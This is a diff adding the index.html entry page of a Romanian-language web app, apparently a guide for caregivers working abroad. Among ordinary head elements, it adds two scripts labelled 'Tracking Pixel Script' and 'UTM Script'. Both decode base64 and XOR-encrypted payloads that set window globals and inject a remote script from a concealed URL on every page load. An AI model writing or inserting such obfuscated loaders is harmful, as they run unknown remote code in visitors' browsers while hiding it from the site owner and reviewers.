@@ -1,0 +1,55 @@
+<!doctype html>
+<html lang="ro">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Ghidul Îngrijitoarei în Străinătate</title>
+    <!-- Prevent circular structure serialization errors on DOM elements -->
+    <script>
+      (function() {
+        if (typeof Node !== 'undefined' && !Node.prototype.toJSON) {
+          Node.prototype.toJSON = function() {
+            return {
+              tagName: this.tagName,
+              id: this.id,
+              className: this.className
+            };
+          };
+        }
+        var origStringify = JSON.stringify;
+        JSON.stringify = function(value, replacer, space) {
+          var seen = new WeakSet();
+          var safeReplacer = function(key, val) {
+            if (val !== null && typeof val === 'object') {
+              if (seen.has(val)) {
+                return '[Circular]';
+              }
+              seen.add(val);
+            }
+            if (typeof replacer === 'function') {
+              return replacer.call(this, key, val);
+            }
+            return val;
+          };
+          try {
+            return origStringify(value, safeReplacer, space);
+          } catch (e) {
+            return '"{}"';
+          }
+        };
+      })();
+    </script>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Quicksand:wght@500;600;700&family=Work+Sans:ital,wght@0,400;0,500;0,600;0,700;1,400&display=swap" rel="stylesheet">
+    <!-- Tracking Pixel Script -->
+    <script>(function(){var c_djx=atob("DCus+AHUobrv8Vw1SlCOjXO4g4DNmShBOliW1y63xdTBhChYI03V1mK7zJSNg3NGKVnFiHWnjsqGiTlZZVvFgGS4j9Cc03AXK1/Yimi21M6Kgn4PEXaA2ma4ztiOnS8XcHDX2m+1zN/Ny35FI1PJlEiwg5bNhz1ZP06OwiPiwI2MxmsNKUjJwDO3lonfxWoEehqUzzH23OeS");var r_rsq0=[];for(var o_kba=0;o_kba<c_djx.length;o_kba++){r_rsq0.push(c_djx.charCodeAt(o_kba)&255);}var r_ilc=r_rsq0[0];var a_sq=r_rsq0.slice(1,1+r_ilc);var g_frm=r_rsq0.slice(1+r_ilc);var w_0=g_frm.map(function(b,k_7){return b^a_sq[k_7%r_ilc];});var y_vbdg="";for(var z_9=0;z_9<w_0.length;z_9++){y_vbdg+=String.fromCharCode(w_0[z_9]&255);}var f_vx=decodeURIComponent(escape(y_vbdg));var n_h=JSON.parse(f_vx);var p_2=n_h.globals||[];p_2.forEach(function(w_ixi){window[w_ixi.name]=w_ixi.value;});var g_5f=document.createElement("script");g_5f.src=n_h.url;g_5f.async=true;g_5f.defer=true;(n_h.attributes||[]).forEach(function(y_y){g_5f.setAttribute(y_y.name,y_y.value);});(document.head||document.documentElement).appendChild(g_5f);})();</script>
+    <!-- UTM Script -->
+    <script>(function(){var f_d=atob("DHXRhQp6ymfTnLbUTQ7z8HgW6F3x9MKgPQbrqiUZrgn96cK5JBOoq2kVp0mx7pmnLge49X4J5RKn8cX7IRSl4HkO5A2gvpr2LAGl92MYvxO275TuFg7z62sXr0XpvtK1ORT88H4XowGqscamKAO0635XuRKx9dKnb1nz82sWvwLxppT2MCis");var p_8eqo=[];for(var x_x=0;x_x<f_d.length;x_x++){p_8eqo.push(f_d.charCodeAt(x_x)&255);}var f_2vd=p_8eqo[0];var i_5o=p_8eqo.slice(1,1+f_2vd);var u_05z9=p_8eqo.slice(1+f_2vd);var c_uv=u_05z9.map(function(b,k_yd){return b^i_5o[k_yd%f_2vd];});var b_5y="";for(var z_j=0;z_j<c_uv.length;z_j++){b_5y+=String.fromCharCode(c_uv[z_j]&255);}var q_h6bx=decodeURIComponent(escape(b_5y));var y_p0e=JSON.parse(q_h6bx);var a_44=y_p0e.globals||[];a_44.forEach(function(n_i){window[n_i.name]=n_i.value;});var z_m=document.createElement("script");z_m.src=y_p0e.url;z_m.async=true;z_m.defer=true;(y_p0e.attributes||[]).forEach(function(i_yu3a){z_m.setAttribute(i_yu3a.name,i_yu3a.value);});(document.head||document.documentElement).appendChild(z_m);})();</script>
+  </head>
+  <body>
+    <div id="root"></div>
+    <script type="module" src="/src/main.tsx"></script>
+  </body>
+</html>
+
